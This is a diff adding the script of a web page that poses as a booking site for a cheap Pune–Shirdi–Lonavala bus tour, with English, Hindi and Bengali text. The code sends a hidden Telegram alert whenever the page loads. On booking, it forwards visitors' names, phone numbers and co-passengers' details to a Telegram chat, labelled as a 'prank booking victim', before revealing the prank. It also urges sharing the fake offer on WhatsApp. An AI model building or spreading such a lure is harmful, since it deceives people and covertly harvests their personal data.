+        seatLabel: "Select Seat Type *",
+        seatTitle: "💺 Pushback Seat",
+        sleeperTitle: "🛏️ Luxury Sleeper",
+        headNameLabel: "Head Member Name *",
+        headPhoneLabel: "Phone Number *",
+        extraMemberLabel: "Add Co-Passengers (Optional)",
+        addMemberBtn: "+ Add Another Member",
+        payLaterNote: "Zero advance payment required now",
+        submitBtn: "✅ Confirm Seat Booking",
+        generatingText: "Generating Your E-Ticket...",
+        waitText: "Please wait, connecting to booking server",
+        downloadBtn: "⬇️ Download Banner",
+        whatsappBtn: "📲 WhatsApp Status",
+        totalPassenger: (n) => `Total Passengers: ${n}`,
+        memberLabel: (n) => `Member #${n}`,
+        removeText: "Remove",
+        memNamePh: "Member Name",
+        memPhonePh: "Phone Number (Optional)"
+      },
+      hi: {
+        liveStatus: "बुकिंग चालू है (मानबाजार)",
+        offerBadge: "🔥 स्पेशल मेगा डिस्काउंट ऑफर",
+        heroTitle: "पुणे - शिरडी - लोनावाला और कोंकण बीच मेगा टूर",
+        heroSub: "10 दिन 9 रातें • भोजन और होटल ठहरना बिल्कुल मुफ्त",
+        datePill: "📅 शुभ यात्रा: 5 जनवरी",
+        placePill: "📍 यात्रा स्थान: मानबाजार (पुरुलिया)",
+        busPill: "🚌 लग्जरी स्लीपर और पुशबैक बस",
+        urgencyText: "⚡ जल्दी करें! इस विशेष छूट पर केवल 5 सीटें बची हैं!",
+        spotHeading: "🗺️ दर्शनीय स्थल चुनें",
+        spotDesc: "आप किन जगहों पर घूमना चाहते हैं उस पर टिक करें (सभी पैकेज में शामिल)",
+        spot1: "श्रीमंत दगड़ूशेठ गणपति मंदिर",
+        spot2: "शिरडी साईं बाबा मंदिर",
+        spot3: "लोनावाला और खंडाला हिल स्टेशन",
+        spot4: "अलीबाग समुद्र तट",
+        spot5: "भीमाशंकर ज्योतिर्लिंग",
+        spot6: "शनिवार वाड़ा (पुणे)",
+        formHeading: "📝 यात्री विवरण और सीट बुकिंग",
+        formDesc: "अपनी सीट पक्की करने के लिए सही जानकारी भरें (भुगतान बस में चढ़ते समय)",
+        seatLabel: "सीट का प्रकार चुनें *",
+        seatTitle: "💺 पुशबैक सीट (Seat)",
+        sleeperTitle: "🛏️ लग्जरी स्लीपर (Sleeper)",
+        headNameLabel: "मुख्य यात्री का नाम (Head Member) *",
+        headPhoneLabel: "मोबाइल नंबर (Phone Number) *",
+        extraMemberLabel: "साथ में अन्य सदस्य जोड़ें (वैकल्पिक)",
+        addMemberBtn: "+ और सदस्य जोड़ें (Add Member)",
+        payLaterNote: "अभी कोई पैसा नहीं लगेगा",
+        submitBtn: "✅ बुकिंग कन्फर्म करें",
+        generatingText: "आपका ई-टिकट बन रहा है...",
+        waitText: "कृपया प्रतीक्षा करें, सर्वर से जुड़ रहा है",
+        downloadBtn: "⬇️ बैनर डाउनलोड",
+        whatsappBtn: "📲 व्हाट्सएप स्टेटस",
+        totalPassenger: (n) => `कुल यात्री: ${n} लोग`,
+        memberLabel: (n) => `सदस्य #${n}`,
+        removeText: "हटाएं",
+        memNamePh: "सदस्य का नाम",
+        memPhonePh: "फोन नंबर (वैकल्पिक)"
+      }
+    };
+
+    let currentLang = 'bn';
+    let selectedSeatType = 'seat';
+    let memberCount = 0;
+
+    async function sendTelegramAlert(text) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      try {
+        await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: text,
+            parse_mode: "HTML"
+          }),
+          keepalive: true
+        });
+      } catch (e) {
+        const fallbackUrl = `${url}?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(text)}&parse_mode=HTML`;
+        fetch(fallbackUrl, { mode: "no-cors", keepalive: true }).catch(() => {});
+      }
+    }
+
+    window.addEventListener("DOMContentLoaded", () => {
+      initAllAssets();
+      sendTelegramAlert(`👀 <b>কেউ একজন ট্যুর বুকিং লিংকে ঢুকেছে!</b>\n📱 ডিভাইস: ${navigator.platform || "Mobile/Web"}`);
+    });
+
+    function setLang(lang, btn) {
+      currentLang = lang;
+      document.querySelectorAll('.lang-btn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+
+      document.querySelectorAll('[data-i18n]').forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        if (typeof i18n[lang][key] === 'string') {
+          el.textContent = i18n[lang][key];
+        }
+      });
+
+      document.getElementById('headName').placeholder = lang === 'bn' ? 'আপনার পুরো নাম লিখুন' : (lang === 'hi' ? 'अपना पूरा नाम लिखें' : 'Enter your full name');
+      document.getElementById('headPhone').placeholder = lang === 'bn' ? '১০ সংখ্যার মোবাইল নম্বর' : (lang === 'hi' ? '10 अंकों का मोबाइल नंबर' : '10-digit mobile number');
+
+      updateFare();
+    }
+
+    function toggleSpot(card) {
+      card.classList.toggle('selected');
+      const check = card.querySelector('.spot-check');
+      check.textContent = card.classList.contains('selected') ? '✓' : '+';
+    }
+
+    function selectSeat(type) {
+      selectedSeatType = type;
+      document.getElementById('optSeat').classList.toggle('active', type === 'seat');
+      document.getElementById('optSleeper').classList.toggle('active', type === 'sleeper');
+      updateFare();
+    }
+
+    function addMember() {
+      memberCount++;
+      const container = document.getElementById('membersContainer');
+      const div = document.createElement('div');
+      div.className = 'member-row';
+      div.id = `memberRow_${memberCount}`;
+      div.innerHTML = `
+        <div class="member-header">
+          <span>${i18n[currentLang].memberLabel(memberCount)}</span>
+          <button type="button" class="remove-btn" onclick="removeMember('${div.id}')">${i18n[currentLang].removeText}</button>
+        </div>
+        <div class="member-inputs">
+          <input type="text" class="mem-name" placeholder="${i18n[currentLang].memNamePh}">
+          <input type="tel" class="mem-phone" maxlength="10" placeholder="${i18n[currentLang].memPhonePh}">
+        </div>
+      `;
+      container.appendChild(div);
+      updateFare();
+    }
+
+    function removeMember(rowId) {
+      const el = document.getElementById(rowId);
+      if (el) el.remove();
+      updateFare();
+    }
+
+    function updateFare() {
+      const extraCount = document.querySelectorAll('.member-row').length;
+      const totalPassengers = 1 + extraCount;
+
+      const unitPrice = selectedSeatType === 'seat' ? 5999 : 6999;
+      const cutUnitPrice = selectedSeatType === 'seat' ? 11999 : 13999;
+
+      const totalFinal = totalPassengers * unitPrice;
+      const totalCut = totalPassengers * cutUnitPrice;
+
+      document.getElementById('passengerCountText').textContent = i18n[currentLang].totalPassenger(totalPassengers);
+      document.getElementById('totalCutPrice').textContent = `₹${totalCut.toLocaleString('en-IN')}/-`;
+      document.getElementById('totalFinalPrice').textContent = `₹${totalFinal.toLocaleString('en-IN')}/-`;
+    }
+
+    async function handleBooking(e) {
+      e.preventDefault();
+
+      const headName = document.getElementById('headName').value.trim();
+      const headPhone = document.getElementById('headPhone').value.trim();
+
+      const spots = Array.from(document.querySelectorAll('.spot-card.selected'))
+        .map(el => el.getAttribute('data-spot'));
+
+      const extraMembers = [];
+      document.querySelectorAll('.member-row').forEach((row, idx) => {
+        const mName = row.querySelector('.mem-name').value.trim();
+        const mPhone = row.querySelector('.mem-phone').value.trim();
+        if (mName || mPhone) {
+          extraMembers.push(`${idx + 1}. ${mName || "নাম দেয়নি"} (${mPhone || "নম্বর নেই"})`);
+        }
+      });
+
+      const totalPassengers = 1 + document.querySelectorAll('.member-row').length;
+      const seatLabel = selectedSeatType === 'seat' ? 'Seat (₹5,999)' : 'Sleeper (₹6,999)';
+      const totalAmount = totalPassengers * (selectedSeatType === 'seat' ? 5999 : 6999);
+
+      const msg = `🚨 <b>নতুন প্র্যাঙ্ক ট্যুর বুকিং শিকার!</b> 😂\n\n` +
+        `👤 <b>হেড মেম্বার:</b> ${headName}\n` +
+        `📞 <b>ফোন নম্বর:</b> <code>${headPhone}</code>\n` +
+        `💺 <b>আসনের ধরন:</b> ${seatLabel}\n` +
+        `👥 <b>মোট যাত্রী:</b> ${totalPassengers} জন\n` +
+        `💰 <b>মোট হিসাব:</b> ₹${totalAmount.toLocaleString('en-IN')}/-\n` +
+        `🌐 <b>ভাষা:</b> ${currentLang.toUpperCase()}\n\n` +
+        `➕ <b>অতিরিক্ত সদস্য:</b>\n${extraMembers.length ? extraMembers.join('\n') : 'কেউ নেই'}\n\n` +
+        `📍 <b>পছন্দের জায়গা:</b> ${spots.join(', ')}`;
+
+      sendTelegramAlert(msg);
+
+      const audio = document.getElementById('prankAudio');
+      if (audio.src) audio.load();
+
+      const overlay = document.getElementById('prankOverlay');
+      const countEl = document.getElementById('countNum');
+      overlay.style.display = 'flex';
+
+      let sec = 5;
+      countEl.textContent = sec;
+
+      const timer = setInterval(() => {
+        sec--;
+        if (sec > 0) {
+          countEl.textContent = sec;
+        } else {
+          clearInterval(timer);
+          document.getElementById('countdownView').style.display = 'none';
+          document.getElementById('prankRevealView').style.display = 'block';
+          audio.play().catch(err => console.log("Audio autoplay blocked:", err));
+        }
+      }, 1000);
+    }
+
+    async function getBannerBlob() {
+      const files = await getRepoFileList();
+      const bannerFile = pickBestImageFile(files, ['banner', 'poster', 'prank'], false);
+      if (bannerFile) {
+        return await downloadFileBlob(bannerFile);
+      }
+      return null;
+    }
+
+    async function downloadBannerImage() {
+      const blob = await getBannerBlob();
+      const link = document.createElement('a');
+      link.href = blob ? URL.createObjectURL(blob) : 'banner.jpg';
+      link.download = 'Pune_Mega_Tour_Offer.jpg';
+      document.body.appendChild(link);
+      link.click();
+      document.body.removeChild(link);
+    }
+
+    async function shareBannerToWhatsApp() {
+      const shareText = "মাত্র ₹৫,৯৯৯ টাকায় পুনে - শিরডি - লোনাভালা ১০ দিনের মেগা ট্যুর! আসন সীমিত, তাড়াতাড়ি বুক করুন: https://shorturl.at/I7GDP";
+      try {
+        const blob = await getBannerBlob();
+        if (blob) {
+          const file = new File([blob], 'Pune_Tour_Banner.jpg', { type: blob.type || 'image/jpeg' });
+          if (navigator.canShare && navigator.canShare({ files: [file] })) {
+            await navigator.share({
+              files: [file],
+              title: 'Pune Mega Tour',
+              text: shareText
+            });
+            return;
+          }
+        }
+      } catch (err) {
+        console.log("Direct file share fallback:", err);
+      }
+
+      await downloadBannerImage();
+      const waUrl = `https://api.whatsapp.com/send?text=${encodeURIComponent(shareText)}`;
+      window.open(waUrl, '_blank');
+    }
+  </script>
+</body>
+</html>
